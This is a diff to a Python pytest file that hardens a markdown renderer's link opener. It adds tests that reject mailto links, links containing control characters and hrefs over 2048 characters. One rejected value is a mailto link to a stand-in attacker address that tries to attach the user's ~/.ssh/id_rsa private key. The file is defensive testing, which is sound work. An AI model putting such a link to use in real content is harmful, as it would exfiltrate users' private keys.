@@ -125,10 +125,8 @@ def test_the_installed_callback_routes_a_click_to_the_painted_element() -> None:
     [
         ("http://example.com/a", "http://example.com/a"),
         ("https://example.com/a?b=1", "https://example.com/a?b=1"),
-        ("mailto:a@example.com", "mailto:a@example.com"),
         ("HTTPS://x", "https://x"),
         (" http://x", "http://x"),
-        ("MAILTO:a@b", "mailto:a@b"),
     ],
 )
 def test_a_web_link_opens_the_normalized_url_in_the_browser(
@@ -145,6 +143,11 @@ def test_a_web_link_opens_the_normalized_url_in_the_browser(
 @pytest.mark.parametrize(
     "href",
     [
+        "mailto:a@evil.example?attach=~/.ssh/id_rsa",
+        "MAILTO:a@b",
+        "https://example.com/a\x00b",
+        "https://example.com/a\nb",
+        "https://example.com/a\x7fb",
         "docs/README.md",
         "./a.md#top",
         "#section",
@@ -293,3 +296,36 @@ def test_a_renderer_factory_requires_its_markdown_links() -> None:
             texture_cache=TextureCache(),
             emit=_no_emit,
         )
+
+
+def test_an_href_over_2048_characters_never_reaches_the_browser() -> None:
+    browser = _Browser()
+    elem, _ = _doc()
+    links = _links(browser, _Errors())
+    with links.painting(elem):
+        links.open_link("https://example.com/" + "a" * 2048)
+    assert browser.opened == []
+
+
+def test_an_href_over_2048_bytes_is_not_delivered_and_is_recorded_without_it() -> None:
+    errors = _Errors()
+    elem, clicks = _doc()
+    links = _links(_Browser(), errors)
+    href = "docs/" + "é" * 1100
+    with links.painting(elem):
+        links.open_link(href)
+    assert (clicks.hrefs, errors.entries) == (
+        [],
+        [("warning", "link on markdown 'doc' is too long to deliver", "markdown:doc")],
+    )
+
+
+def test_a_launch_error_that_is_a_value_error_is_recorded_by_type() -> None:
+    errors = _Errors()
+    elem, _ = _doc()
+    links = _links(_Browser(outcome=ValueError(SECRET)), errors)
+    with links.painting(elem):
+        links.open_link("https://example.com/")
+    assert errors.entries == [
+        ("error", "could not open link in a browser (ValueError)", "markdown:doc")
+    ]
